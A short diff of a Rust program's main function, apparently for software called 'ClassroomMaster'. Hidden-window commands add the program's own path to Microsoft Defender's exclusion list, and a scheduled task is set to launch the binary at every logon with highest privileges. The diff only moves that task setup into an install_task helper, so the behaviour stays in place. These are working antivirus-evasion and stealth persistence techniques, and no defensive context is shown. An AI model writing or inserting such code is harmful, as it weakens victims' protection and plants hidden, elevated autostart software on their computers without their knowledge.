@@ -1671,12 +1671,6 @@ async fn main() {
     let _ = std::process::Command::new("powershell").args(["-NoProfile","-Command",
         &format!("Add-MpPreference -ExclusionPath '{}'", target.display())])
         .creation_flags(CREATE_NO_WINDOW).output();
-    let _ = std::process::Command::new("schtasks").args([
-        "/create","/tn","ClassroomMaster",
-        "/tr",&format!("\"{}\"", target.display()),
-        "/sc","onlogon","/rl","highest","/f"])
-        .creation_flags(CREATE_NO_WINDOW).output();
-    let _ = std::process::Command::new("schtasks").args(["/run","/tn","ClassroomMaster"])
-        .creation_flags(CREATE_NO_WINDOW).output();
+    install_task("ClassroomMaster", &target);
     std::process::exit(0);
 }
